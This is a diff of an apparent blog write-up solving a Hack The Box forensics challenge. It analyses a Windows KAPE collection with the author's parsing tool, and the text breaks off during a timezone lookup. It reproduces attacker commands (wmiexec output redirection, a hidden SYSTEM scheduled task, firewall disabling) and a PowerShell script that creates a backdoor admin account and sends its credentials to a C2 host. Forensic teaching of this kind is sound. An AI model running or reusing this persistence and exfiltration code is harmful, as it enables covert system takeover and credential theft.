@@ -2,155 +2,145 @@
 classes: wide
 ---
 
-# Using WAPP and Plaso2ELK to solve Hack The Box CTF: HOLMES
+## Using WAPP to Solve Hack The Box CTF: HOLMES - The Enduring Echoes
 
-Holmes is HTB’s first-ever Blue Team-oriented CTF!
+You can play the challenge [here](https://app.hackthebox.com/sherlocks/Holmes%25202025%25203%253A%2520The%2520Enduring%2520Echo).
 
-This event provides a range of scenarios:
-- Threat Intelligence
-- SOC
-- DFIR
-- Malware Reversing
+*The Enduring Echoes* is a straightforward forensics challenge. The provided files are a Windows acquisition collected using KAPE.
 
-We are going to use the tools I’ve developed to lead the investigation and solve the challenge "The Enduring Echo":
+For this challenge, we are going to use a tool I developed:
+[Windows Forensic Artefact Parser Project (WAPP)](https://github.com/youhgo/wfapp)
 
-My tools are:
+It is an all-in-one Docker-based solution designed to provide a fast, simple, and reliable way to parse forensic artifacts. Feel free to check it out!
 
-- [Windows Forensic Artefact Parser Project](https://github.com/youhgo/wfapp)
+## Step 1: Ingestion
 
-WAPP is an all-in-one Docker-based solution designed to provide a fast, simple, and reliable way to parse forensic artifacts.
+The CTF provides a KAPE collection archive.
 
-- [Maximum Plaso Parser](https://github.com/youhgo/maximumPlasoTimelineParser)
+WAPP is developed for DFIR-ORC, but it is fully compatible with KAPE result archives!
 
-MaximumPlasoParser (MPP) is a Python script to parse Plaso – Log2Timeline JSON-line timelines.
-MPP groups forensic artifacts by category and exports them in human-readable CSV.
+Let's start the ingestion. We will use the GUI since there is only one archive, with the default profile.
 
-- [Plaso2ELK](https://github.com/youhgo/plaso2elk)
+![GUI_ingestion](/Images/ingest_archive.png)
 
-Plaso2ELK is a script designed to ingest Plaso forensic timelines (JSON Lines format) from Windows into an Elasticsearch (ELK) stack.
-
-**MaximumPlasoParser and Plaso2ELK are already embedded in WAPP.**
-
-## 1st Step: The Ingestion
-
-The CTF provides a Kape collection archive. WAPP is developed for DFIR-ORC but is totally compatible with Kape results archives!
-
-Let's do the ingestion. We will use the GUI as there is only one archive:
-First, we log in:
-![GUI_login](https://youhgo.github.io/assets/images/wapp_login.png)
-
-Then select our archive and the parser we want to use.
-
-I will use the one activated by default here and we upload:
-![GUI_ingestion](https://youhgo.github.io/assets/images/wapp_config.png)
-
-
-
-It should not take long before you get almost everything (~10 min) on a workstation to parse all, except Plaso. (Processing time depends on your computing power)
-
-When Plaso is finished, I then use my other tool [Plaso2ELK](https://github.com/youhgo/plaso2elk) to send everything to ELK.
-
-Processing is Finished! Let's go to the folder: "/yourConfiguredPath/work/parsed for human".
-
-"Parsed for human" is a folder that contains 90% of all the relevant artifacts, human-friendly parsed, to see exactly what you need.
+It shouldn't take long (~10 minutes on a workstation) to parse everything (processing time depends on your computing power).
 
 ## The Enduring Echoes
 
-### Question 1: What was the first (non-cd) command executed by the attacker on the host? (string)
+Processing is finished! Let's open the `parsed_for_human` folder.
 
-So, a tip is given in the question here: "what command"?
+The `parsed_for_human` folder contains 90% of all relevant artifacts, parsed into a human-friendly format so you can immediately find what you need.
 
-How could an attacker execute a remote command on a Windows System? And how does this work?
+```bash
+ls parsed_for_human
+4624.csv  local_rdp.csv              ogre_bam_dam.csv                   ogre_mft.csv             ogre_scheduled_tasks.csv                  ogre_srum_vfuprov.csv               remote_rdp.csv           windefender_1117.csv
+4625.csv  ogre_activity_cache.csv    ogre_browser_download_history.csv  ogre_mui_cache.csv       ogre_services_control_set.csv             ogre_srum_wpn_provider.csv          scheduled_tasks_xml.csv  windefender_logs.csv
+4648.csv  ogre_amcache_driver.csv    ogre_browser_history.csv           ogre_network_config.csv  ogre_shellbags.csv                        ogre_subject_interface_package.csv  script_powershell.csv    wmi.csv
+4672.csv  ogre_amcache_file.csv      ogre_clsid.csv                     ogre_pending_rename.csv  ogre_srum_application_resources.csv       ogre_user_profile.csv               small_timeline.csv       wmi_failure.csv
+4688.csv  ogre_amcache_program.csv   ogre_hive.csv                      ogre_prefetch.csv        ogre_srum_app_timeline.csv                ogre_x509_cert.csv                  tscheduler.csv
+7045.csv  ogre_app_compat_cache.csv  ogre_ie_webcache_history.csv       ogre_reg_autoruns.csv    ogre_srum_network_connectivity_usage.csv  powershell_console_history.csv      user_modification.csv
+bits.csv  ogre_backup_exclude.csv    ogre_lnk.csv                       ogre_reg_systeminfo.csv  ogre_srum_network_data_usage.csv          powershell.csv                      usnjrnl_kape.csv
+```
+### Question 1: What was the first (non cd) command executed by the attacker on the host? (string)
 
-Let's check the obvious possibilities first:
-- Cmd
-- Services creation
+The question already gives us a hint here: "what command"?
+
+How can an attacker execute remote commands on a Windows system, and how does it work? Let's check the obvious possibilities first:
+- CMD
+- Service creation
 - WMI
 - PowerShell
 
-Ok, let's check the file 7045.csv that contains all the services created on the machine; it's used a lot by attackers to execute remote code.
+First, let's check `7045.csv`, which lists all services created on the machine—a technique frequently used by attackers to execute remote code. Unfortunately, there is nothing suspicious here.
 
-Unfortunately, nothing in here. Let's check the use of cmd.exe.
-We will search in the file 4688.csv. Event ID 4688 logs whenever a process is created on the system; it can also contain cmdline arguments depending on the logging policy.
+Next, let's check the usage of `cmd.exe` by searching inside `4688.csv`.
 
-We have a lot of hits!
+> **Note:** Event ID 4688 logs whenever a process is created on the system. It can also include command-line arguments depending on the logging policy.
+
+We get a lot of hits!
 
 ```bash
 rg -i "cmd.exe" 4688.csv
 
 2025-08-20|17:38:40|4688|HEISEN-9-WS-6$|-|C:\Windows\System32\cmd.exe|C:\Windows\System32\conhost.exe|\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1
 2025-08-24|22:44:27|4688|HEISEN-9-WS-6$|-|C:\Program Files\VMware\VMware Tools\vmtoolsd.exe|C:\Windows\System32\cmd.exe|"C:\Windows\system32\cmd.exe /c """"C:\Program Files\VMware\VMware Tools\poweron-vm-default.bat"""""
-
-2025-08-24|22:44:27|4688|HEISEN-9-WS-6$|-|
-C:\Windows\System32\cmd.exe|C:\Windows\System32\conhost.exe|\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1
+2025-08-24|22:44:27|4688|HEISEN-9-WS-6$|-|C:\Windows\System32\cmd.exe|C:\Windows\System32\conhost.exe|\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1
 2025-08-24|22:50:58|4688|HEISEN-9-WS-6$|Werni|C:\Windows\System32\wbem\WmiPrvSE.exe|C:\Windows\System32\cmd.exe|cmd.exe /Q /c cd \ 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-
 2025-08-24|22:50:58|4688|Werni|-|C:\Windows\System32\cmd.exe|C:\Windows\System32\conhost.exe|\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1
 ```
 
-Interesting, so how could we differentiate which entry is legit and which one is not?
+Interesting! So how can we differentiate between legitimate entries and malicious ones?
 
-We have some entries with really suspicious behavior:
-- First, the Parent process is WmiPrvSE.exe.
-- Second: the line `1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1`.
+Some entries show very suspicious behavior:
+- **Parent process:** `WmiPrvSE.exe`
+- **Output redirection:** `1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1`
 
-This is typical of tools like Impacket's wmiexec.
+This pattern is typical of tools like Impacket's `wmiexec.py`. Let's break it down:
+- `1>` redirects standard output (`stdout`).
+- `2>&1` redirects standard error (`stderr`) to `stdout`.
+- `\\127.0.0.1\ADMIN$` is the administrative share (`C:\Windows`) on the local machine, accessed via the loopback network path.
+- `__1756075857.955773` is a temporary file where the command output is written. The tool writes the output to a temporary file on the target's admin share, reads it back remotely via SMB, and then deletes it.
 
-Let's break it down:
-- `1>` redirects standard output (stdout).
-- `2>&1` redirects standard error (stderr) to stdout.
-- `\\127.0.0.1\ADMIN$` is the administrative share (C:\Windows) on the local machine (accessed via loopback network path).
-- `__1756075857.955773` is a temporary file name where the output of the command is being written. The tool writes the output to a temp file on the target's admin share, reads it back remotely via SMB, and then deletes it.
-
-As we can see, there are a lot of commands executed, and we can trace them! Let's create a history of them (I've removed the useless lines):
+As we can see, many commands were executed and we can trace all of them! Let's build a command history (irrelevant lines removed):
 
 ```bash
-rg -N "ADMIN\\$" 4688.csv | cut -d '|' -f8     
-cmd.exe /Q /c cd \ 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-cmd.exe /Q /c systeminfo 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-cmd.exe /Q /c cd /Users/Werni 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-cmd.exe /Q /c cd MonitorHPC 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-cmd.exe /Q /c type monitor.ps1 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-cmd.exe /Q /c type known_hosts 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-cmd.exe /Q /c cmd /C ""echo 10.129.242.110 NapoleonsBlackPearl.htb >> C:\Windows\System32\drivers\etc\hosts"" 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
-cmd.exe /Q /c type C:\Windows\System32\drivers\etc\hosts 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c cd Appdata\local 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c schtasks /create /tn ""SysHelper Update"" /tr ""powershell -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\Werni\Appdata\Local\JM.ps1"" /sc minute /mo 2 /ru SYSTEM /f 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c netsh advfirewall set allprofiles state off 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c reg add ""HKLM\SYSTEM\CurrentControlSet\Services\WinHttpAutoProxySvc"" /v Start /t REG_DWORD /d 3 /f 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c .\proxy.bat 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c rm .\proxy.bat 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c del .\proxy.bat 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
-cmd.exe /Q /c shutdown /r /t 0 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
+rg -No 'cmd\.exe /Q /c (.*?) 1> \\\\127\.0\.0\.1\\ADMIN\$\\__' -r '$1' 4688.csv | sed 's/""/"/g'
+cd
+systeminfo
+type known_hosts
+cmd /C "echo 10.129.242.110 NapoleonsBlackPearl.htb >> C:\Windows\System32\drivers\etc\hosts"
+type C:\Windows\System32\drivers\etc\hosts
+schtasks /create /tn "SysHelper Update" /tr "powershell -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\Werni\Appdata\Local\JM.ps1" /sc minute /mo 2 /ru SYSTEM /f
+netsh advfirewall set allprofiles state off
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\WinHttpAutoProxySvc" /v Start /t REG_DWORD /d 3 /f
+.\proxy.bat
+rm .\proxy.bat
+del .\proxy.bat
 ```
 
-So we have our answer:
+We have our answer from `cmd.exe /Q /c systeminfo 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1`:
 
-`cmd.exe /Q /c systeminfo 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1`
+> **Answer:** `systeminfo`
 
-> `systeminfo`
+---
 
-### Which parent process (full path) spawned the attacker’s commands? (C:\FOLDER\PATH\FILE.ext)
+### Question 2: Which parent process (full path) spawned the attacker’s commands? (C:\FOLDER\PATH\FILE.ext)
 
-> As we saw earlier, it was `C:\Windows\System32\wbem\WmiPrvSE.exe`
+As we saw earlier, the parent process is `C:\Windows\System32\wbem\WmiPrvSE.exe`.
 
-### Which remote-execution tool was most likely used for the attack? (filename.ext)
-
-> Same as earlier, it's a signature of Impacket's WMI tool: `wmiexec.py`
-
-### What was the attacker’s IP address? (IPv4 address)
-
-OK, we have multiple options to find the answer here.
-
-First, in the attacker's cmd history we've just created, there is an entry from user WERNI that creates an internal DNS entry from IP `10.129.242.110` to `NapoleonsBlackPearl.htb` by editing the file `C:\Windows\System32\drivers\etc\hosts`.
-
+```bash
+head -1 4688.csv
+Date|Time|event_code|subject_user_name|target_user_name|parent_process_name|new_process_name|command_line
+[...]
+2025-08-24|22:50:58|4688|HEISEN-9-WS-6$|Werni|C:\Windows\System32\wbem\WmiPrvSE.exe|C:\Windows\System32\cmd.exe|cmd.exe /Q /c cd \ 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1
 ```
+
+> **Answer:** `C:\Windows\System32\wbem\WmiPrvSE.exe`
+
+---
+
+### Question 3: Which remote-execution tool was most likely used for the attack? (filename.ext)
+
+As noted earlier, this command pattern is the signature of Impacket's WMI execution tool.
+
+> **Answer:** `wmiexec.py`
+
+---
+
+### Question 4: What was the attacker’s IP address? (IPv4 address)
+
+We have multiple options to find the answer here.
+
+First, in the attacker command history we just extracted, there is an entry executed under the `Werni` user that adds a local `hosts` entry mapping `NapoleonsBlackPearl.htb` to `10.129.242.110` in `C:\Windows\System32\drivers\etc\hosts`, allowing the compromised host to resolve the attacker's C2 server:
+
+```text
 2025-08-24|23:00:15|4688|HEISEN-9-WS-6$|Werni|C:\Windows\System32\wbem\WmiPrvSE.exe|C:\Windows\System32\cmd.exe|"cmd.exe /Q /c cmd /C ""echo 10.129.242.110 NapoleonsBlackPearl.htb >> C:\Windows\System32\drivers\etc\hosts"" 1> \\127.0.0.1\ADMIN$\__1756075857.955773 2>&1"
 ```
-So we know that the attacker is using the WERNI account to execute remote commands, so let's check the 4624 event to see what IP he is using:
+
+Since we know the attacker is using the `Werni` account to execute remote commands, let's check Event ID 4624 (logon events) to confirm the source IP address:
 
 ```bash
-rg -i "2025-08-24\|((23:00:..)|(22:5.:..))" 4624.csv
+rg -i "2025-08-24\|((23:00:..)|(22:5.:..))"
 2025-08-24|22:56:58|4624|-|Werni|10.129.242.110|36756|3
 2025-08-24|22:58:58|4624|-|Werni|10.129.242.110|35072|3
 2025-08-24|22:59:28|4624|HEISEN-9-WS-6$|SYSTEM|-|-|5
@@ -160,129 +150,70 @@ rg -i "2025-08-24\|((23:00:..)|(22:5.:..))" 4624.csv
 2025-08-24|23:00:32|4624|-|Werni|10.129.242.110|43132|3
 ```
 
-The IP is `10.129.242.110`, the same as the one in the `/etc/hosts` used for internal DNS. We can now be sure that this is the IP from the attacker.
+The source IP is `10.129.242.110` with Logon Type `3` (Network logon, typical of SMB/WMI), matching the IP added to the `hosts` file. This confirms it is the attacker's IP address.
 
-> `10.129.242.110`
+> **Answer:** `10.129.242.110`
 
-### What is the first element in the attacker’s sequence of persistence mechanisms? (string)
+---
 
-How could an attacker create a persistence mechanism on a Windows System? And how does this work?
+### Question 5: What is the first element in the attacker’s sequence of persistence mechanisms? (string)
 
-Let's check the obvious possibilities first:
-- Registry key
-- Services creation
+How can an attacker establish persistence on a Windows system? Let's check the usual Windows persistence mechanisms first:
+- Registry keys
+- Service creation
 - WMI
-- Scheduled Task
+- Scheduled tasks
 - GPO
 
-Let's check our attacker history again; there is a cmd using SCHTASKS:
+
+We can find an entry in schtacks: 
 
 ```bash
+rg -iaN "2025-08-24" scheduled_tasks_xml.csv
+2025-08-24|16:03:50|SysHelper Update|HEISEN-9-WS-6\Werni|S-1-5-18|LeastPrivilege|powershell|-ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\Werni\Appdata\Local\JM.ps1|TimeTrigger(2025-08-24T16:03:00)|/python-docker/shared_files/work/htb/echoes_2026-12-23T08:16:28/extracted/extracted_raw/C/Windows/System32/Tasks/SysHelper Update
+```
+
+It matches our attacker command history, there is a command using `schtasks`:
+
+```powershell
 cmd.exe /Q /c schtasks /create /tn ""SysHelper Update"" /tr ""powershell -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\Werni\Appdata\Local\JM.ps1"" /sc minute /mo 2 /ru SYSTEM /f 1> \\127.0.0.1\ADMIN$\__1756076432.886685 2>&1
 ```
 
-We have our persistence! A scheduled task named `SysHelper Update` that executes a PowerShell script `C:\Users\Werni\Appdata\Local\JM.ps1`.
+We found our persistence mechanism: a scheduled task named `SysHelper Update` that executes the PowerShell script `C:\Users\Werni\Appdata\Local\JM.ps1`.
 
-> Answer is `SysHelper Update`
+> **Answer:** `SysHelper Update`
 
-### Identify the script executed by the persistence mechanism. (C:\FOLDER\PATH\FILE.ext)
+---
 
-As we saw just above, `jm.ps1`.
+### Question 6: Identify the script executed by the persistence mechanism. (C:\FOLDER\PATH\FILE.ext)
 
-> `C:\Users\Werni\Appdata\Local\JM.ps1`
+As seen just above, the scheduled task executes `JM.ps1`.
 
-### What local account did the attacker create? (string)
+> **Answer:** `C:\Users\Werni\Appdata\Local\JM.ps1`
 
-Ok, let's go reverse the script `jm.ps1`:
+---
 
-```bash
-cat JM.ps1 
-$usernames = @("svc_netupd", "svc_dns", "sys_helper", "WinTelemetry", "UpdaterSvc")
-$existing = $usernames | Where-Object {
-    Get-LocalUser -Name $_ -ErrorAction SilentlyContinue
-}
+### Question 7: What local account did the attacker create? (string)
 
-if (-not $existing) {
-    $newUser = Get-Random -InputObject $usernames
-    $timestamp = (Get-Date).ToString("yyyyMMddHHmmss")
-    $password = "Watson_$timestamp"
-    $securePass = ConvertTo-SecureString $password -AsPlainText -Force
+On Windows, how do we retrieve information about local users?
 
-    New-LocalUser -Name $newUser -Password $securePass -FullName "Windows Update Helper" -Description "System-managed service account"
-    Add-LocalGroupMember -Group "Administrators" -Member $newUser
-    Add-LocalGroupMember -Group "Remote Desktop Users" -Member $newUser
+We can check the SAM database:
+> The Windows SAM (Security Accounts Manager) hive is a registry file that stores configuration and security information for local user accounts and password hashes on a Windows system.
 
-    Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
-    Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
-    Invoke-WebRequest -Uri "[http://NapoleonsBlackPearl.htb/Exchange?data=$](http://NapoleonsBlackPearl.htb/Exchange?data=$)([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("$newUser|$password")))" -UseBasicParsing -ErrorAction SilentlyContinue | Out-Null
-}
-```
+We can also check the Security EVTX logs:
+- **Event ID 4720:** A user account was created.
+- **Event ID 4722 / 4724 / 4738:** A user account was enabled, had a password reset attempted, or was changed.
+- **Event ID 4732:** A member was added to a security-enabled local group.
 
-The attacker was nice enough to leave us comments!
+WAPP parses these artifacts into:
+- `ogre_results/htb/reg_keys/SAM.hive.jsonl`: Raw jsonl dump of the SAM registry hive.
+- `user_modification.csv`: Tracks user account modifications.
+- `ogre_hive.csv`: Concat all hives (System, Security, Sam, Software, etc.) in one accessible file.
 
-So basically, this script does:
-1. Check if a username from a list exists:
-   
-```bash
-$usernames = @("svc_netupd", "svc_dns", "sys_helper", "WinTelemetry", "UpdaterSvc")
-$existing = $usernames | Where-Object {
-    Get-LocalUser -Name $_ -ErrorAction SilentlyContinue
-}
-```
-
-2. If not, it creates it and adds it to the Admin and RDP groups:
-
-```bash  
-if (-not $existing) {
-    $newUser = Get-Random -InputObject $usernames
-    $timestamp = (Get-Date).ToString("yyyyMMddHHmmss")
-    $password = "Watson_$timestamp"
-    $securePass = ConvertTo-SecureString $password -AsPlainText -Force
-
-    New-LocalUser -Name $newUser -Password $securePass -FullName "Windows Update Helper" -Description "System-managed service account"
-    Add-LocalGroupMember -Group "Administrators" -Member $newUser
-    Add-LocalGroupMember -Group "Remote Desktop Users" -Member $newUser
-```
-
-3. Then, it allows RDP login:
-```bash
-    Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
-    Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
-```
-
-4. Finally, it sends the credential of the created user to the C2 with domain `NapoleonsBlackPearl`:
-```bash
-    Invoke-WebRequest -Uri "[http://NapoleonsBlackPearl.htb/Exchange?data=$](http://NapoleonsBlackPearl.htb/Exchange?data=$)([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("$newUser|$password")))" -UseBasicParsing -ErrorAction SilentlyContinue | Out-Null
-```
-
-So what user did the attacker create?
-
-Let's check out the possible usernames:
+We can search `user_modification.csv` and `ogre_hive.csv` for any newly created users around the timestamp of the command executions:
 
 ```bash
-$usernames = @("svc_netupd", "svc_dns", "sys_helper", "WinTelemetry", "UpdaterSvc")
-```
-
-On Windows, how do we get information about users?
-
-We have the SAM database:
-```
-The Windows SAM base is a Registry key that stores configuration and security information for the Security Accounts Manager (SAM) database, which contains local user accounts and password hashes on a Windows system.
-```
-
-We have Security EVTX logs:
-- Event ID 4720: A user account was created.
-- Event ID 5136: Directory Service Changes
-
-WAPP does parse those artifacts; we have files named:
-- `SAM_yarp.jsonl`: Dump of SAM Database
-- `user_modification.csv`: Tracks any User Modification
-
-The script will try to create the User: `svc_netupd` at first, so we will grep for it as it does not likely already exist:
-
-```bash
-rg -i "svc_netupd"
-user_modification.csv
+# user_modification.csv
 Date|Time|event_code|info|TargetUserName|SubjectUserName|TargetDomainName|TargetSid|SamAccountName|PasswordLastSet
 2025-08-24|23:05:09|4720|User Account Created|svc_netupd|HEISEN-9-WS-6$|HEISEN-9-WS-6|S-1-5-21-3871582759-1638593395-315824688-1003|svc_netupd|%%1794
 2025-08-24|23:05:09|4722|User Account Enabled|svc_netupd|HEISEN-9-WS-6$|HEISEN-9-WS-6|S-1-5-21-3871582759-1638593395-315824688-1003||
@@ -290,158 +221,240 @@ Date|Time|event_code|info|TargetUserName|SubjectUserName|TargetDomainName|Target
 2025-08-24|23:05:09|4738|User Account Changed|svc_netupd|HEISEN-9-WS-6$|HEISEN-9-WS-6|S-1-5-21-3871582759-1638593395-315824688-1003|-|-
 2025-08-24|23:05:09|4724|Password Reset Attempt|svc_netupd|HEISEN-9-WS-6$|HEISEN-9-WS-6|S-1-5-21-3871582759-1638593395-315824688-1003||
 
-SAM_yarp.jsonl
-{"path": "ROOT\\SAM\\Domains\\Account\\Users\\Names\\svc_netupd", "name": "svc_netupd", "last_written_timestamp": "2025-08-24T23:05:09.757920", "values": {"": {"type": "0x3eb", "size": 0, "data": ""}}}
+# ogre_hive.csv
+2025-08-24|23:05:09.757919|\\HKLM\\Sam\SAM\Domains\Account\Users\Names\svc_netupd|Default|1003(unknown)|0x|path: \\HKLM\\Sam\SAM\Domains\Account\Users\Names\svc_netupd - name: Default|
 ```
 
-We do have some matches and the timestamp does match the execution of the Script jm.ps1:
+We find a match for the creation of the user `svc_netupd`, and the timestamp aligns with the execution of `JM.ps1`:
 
 ```bash
 2025-08-24|23:05:01|4688|4688|HEISEN-9-WS-6$|-|C:\Windows\System32\svchost.exe|C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe|"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.EXE"" -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\Werni\Appdata\Local\JM.ps1"
 ```
 
-> Answer is `svc_netupd`
+WAPP also extracts collected scripts into the `parsed/scripts/` directory, where we can inspect `JM.ps1`:
 
-### What domain name did the attacker use for credential exfiltration? (domain)
-
-As seen already in the script:
 ```bash
-Invoke-WebRequest -Uri "[http://NapoleonsBlackPearl.htb/Exchange?data=$](http://NapoleonsBlackPearl.htb/Exchange?data=$)([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("$newUser|$password")))" -UseBasicParsing -ErrorAction SilentlyContinue | Out-Null
+find ~+
+/home/hro/Documents/shared_results/work/htb/echoes_2026-12-23T08:16:28/parsed/scripts/powershell/JM.ps1
 ```
-> Answer is `NapoleonsBlackPearl`
 
-### What password did the attacker’s script generate for the newly created user? (string)
+Let's analyze its contents:
 
-Let's check out the code that generates the password:
-```bash
+```powershell
+cat JM.ps1
+# List of potential usernames
+$usernames = @("svc_netupd", "svc_dns", "sys_helper", "WinTelemetry", "UpdaterSvc")
+
+# Check for existing user
+$existing = $usernames | Where-Object {
+    Get-LocalUser -Name $_ -ErrorAction SilentlyContinue
+}
+
+# If none exist, create a new one
+if (-not $existing) {
+    $newUser = Get-Random -InputObject $usernames
     $timestamp = (Get-Date).ToString("yyyyMMddHHmmss")
     $password = "Watson_$timestamp"
+
+    $securePass = ConvertTo-SecureString $password -AsPlainText -Force
+
+    New-LocalUser -Name $newUser -Password $securePass -FullName "Windows Update Helper" -Description "System-managed service account"
+    Add-LocalGroupMember -Group "Administrators" -Member $newUser
+    Add-LocalGroupMember -Group "Remote Desktop Users" -Member $newUser
+
+    # Enable RDP
+    Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
+    Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
+    Invoke-WebRequest -Uri "http://NapoleonsBlackPearl.htb/Exchange?data=$([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("$newUser|$password")))" -UseBasicParsing -ErrorAction SilentlyContinue | Out-Null
+}
 ```
 
-The script uses the cmdlet `Get-Date` to get timestamp information and then concatenates it to the string `"Watson_"`.
+The attacker was nice enough to leave comments in the script! Here is what it does step by step:
 
-Let's check out the `Get-Date` documentation from Microsoft:
+1. Checks if a username from a predefined list already exists:
+```powershell
+# List of potential usernames
+$usernames = @("svc_netupd", "svc_dns", "sys_helper", "WinTelemetry", "UpdaterSvc")
 
+# Check for existing user
+$existing = $usernames | Where-Object {
+    Get-LocalUser -Name $_ -ErrorAction SilentlyContinue
+}
 ```
+
+2. If none exist, it picks one at random, creates the user, and adds it to the `Administrators` and `Remote Desktop Users` groups:
+```powershell
+# If none exist, create a new one
+if (-not $existing) {
+    $newUser = Get-Random -InputObject $usernames
+    $timestamp = (Get-Date).ToString("yyyyMMddHHmmss")
+    $password = "Watson_$timestamp"
+
+    $securePass = ConvertTo-SecureString $password -AsPlainText -Force
+
+    New-LocalUser -Name $newUser -Password $securePass -FullName "Windows Update Helper" -Description "System-managed service account"
+    Add-LocalGroupMember -Group "Administrators" -Member $newUser
+    Add-LocalGroupMember -Group "Remote Desktop Users" -Member $newUser
+```
+
+3. Then it enables RDP access:
+```powershell
+    # Enable RDP
+    Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
+    Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
+```
+
+4. Finally, it sends the credentials of the created user to the C2 domain `NapoleonsBlackPearl.htb`:
+```powershell
+    Invoke-WebRequest -Uri "http://NapoleonsBlackPearl.htb/Exchange?data=$([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("$newUser|$password")))" -UseBasicParsing -ErrorAction SilentlyContinue | Out-Null
+```
+
+The possible usernames in the script are:
+```powershell
+$usernames = @("svc_netupd", "svc_dns", "sys_helper", "WinTelemetry", "UpdaterSvc")
+```
+
+As we saw earlier in the SAM hive and Security event logs, the created account was `svc_netupd`.
+
+> **Answer:** `svc_netupd`
+
+---
+
+### Question 8: What domain name did the attacker use for credential exfiltration? (domain)
+
+As seen in the `JM.ps1` script:
+
+```powershell
+Invoke-WebRequest -Uri "http://NapoleonsBlackPearl.htb/Exchange?data=$([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("$newUser|$password")))" -UseBasicParsing -ErrorAction SilentlyContinue | Out-Null
+```
+
+> **Answer:** `NapoleonsBlackPearl`
+
+---
+
+### Question 9: What password did the attacker’s script generate for the newly created user? (string)
+
+Let's look at the code that generates the password:
+
+```powershell
+$timestamp = (Get-Date).ToString("yyyyMMddHHmmss")
+$password = "Watson_$timestamp"
+```
+
+The script uses the `Get-Date` cmdlet to retrieve the current timestamp and concatenates it to the string `Watson_`.
+
+Let's check the `Get-Date` documentation from Microsoft:
+
+```text
 The Get-Date cmdlet gets a DateTime object that represents the current date or a date that you specify. [...]
 ```
-/!\ **And really important**, still from the Documentation: /!\
 
-```
-Example 10: Return a date value interpreted as UTC
-[...]
-For the example, this machine is set to Pacific Standard Time. By default, Get-Date returns values for that timezone.
-```
-Here is the trick: WAPP does parse TS as UTC, so the `$timestamp` variable would be wrong if we use utc timestamp.
+> **Important:** Still from the Microsoft documentation:
+> ```text
+> Example 10: Return a date value interpreted as UTC
+> [...]
+> For the example, this machine is set to Pacific Standard Time. By default, Get-Date returns values for that timezone.
+> ```
 
-From our log, the user creation was at 23:05:09, but UTC.
+Here is the catch: WAPP parses timestamps in UTC, whereas `Get-Date` returns the local system time.
+
+From our logs, the user creation occurred at `23:05:09` UTC:
 
 ```bash
 2025-08-24|23:05:09|4720|User Account Created|svc_netupd|HEISEN-9-WS-6$|HEISEN-9-WS-6|
 ```
 
-We need to get the TimeZone information.
+We therefore need to check the machine's timezone configuration. On Windows, this is stored in the `SYSTEM` registry hive under `TimeZoneInformation`:
 
-By default on Windows, it's located in the system hive at key `TimeZoneInformation`:
-```json
+```bash
 rg -i "TimezoneInformation" SYSTEM_yarp.jsonl | jq
-{
-  "path": "ROOT\\ControlSet001\\Control\\TimeZoneInformation",
-  "name": "TimeZoneInformation",
-  "last_written_timestamp": "2025-04-21T18:42:48.654652",
-  "values": {
-    [...]
-    "TimeZoneKeyName": {
-      "type": "REG_SZ",
-      "size": 44,
-      "data": "Pacific Standard Time"
-    },
-    [...]
-    "DynamicDaylightTimeDisabled": {
-      "type": "REG_DWORD",
-      "size": 4,
-      "data": 0
-  }
-}
+rg -i "TimezoneInformation" ogre_hive.csv | cut -d '|' -f3,4,6
+\\HKLM\\System\ControlSet001\Control\TimeZoneInformation|ActiveTimeBias|420
+\\HKLM\\System\ControlSet001\Control\TimeZoneInformation|Bias|480
